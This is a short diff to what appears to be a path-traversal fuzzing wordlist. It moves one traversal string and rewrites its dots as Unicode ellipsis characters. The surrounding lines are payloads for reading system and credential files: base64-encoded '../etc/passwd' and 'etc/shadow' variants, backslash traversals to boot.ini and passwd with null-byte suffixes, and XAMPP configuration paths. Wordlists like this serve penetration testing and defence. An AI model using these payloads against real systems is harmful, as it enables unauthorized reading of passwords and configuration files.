@@ -2163,7 +2163,6 @@ Li4vZXRjL3Bhc3N3ZA==
 Li4vZXRjL3Bhc3N3ZCUwMA==
 ZXRjL3Bhc3N3ZA==
 ZXRjL3NoYWRvdyUwMA==
-\.....\\\.....\\\.....\\\
 \..\..\..\..\..\..\..\..\..\..\boot.ini
 \..\..\..\..\..\..\..\..\..\..\etc\passwd
 \..\..\..\..\..\..\..\..\..\..\etc\passwd%00
@@ -2234,6 +2233,7 @@ ZXRjL3NoYWRvdyUwMA==
 \xampp\tomcat\conf\web.xml
 \xampp\webalizer\webalizer.conf
 \xampp\webdav\webdav.txt
+\…..\\\…..\\\…..\\\
 _config.php
 admin/access_log
 config.asp
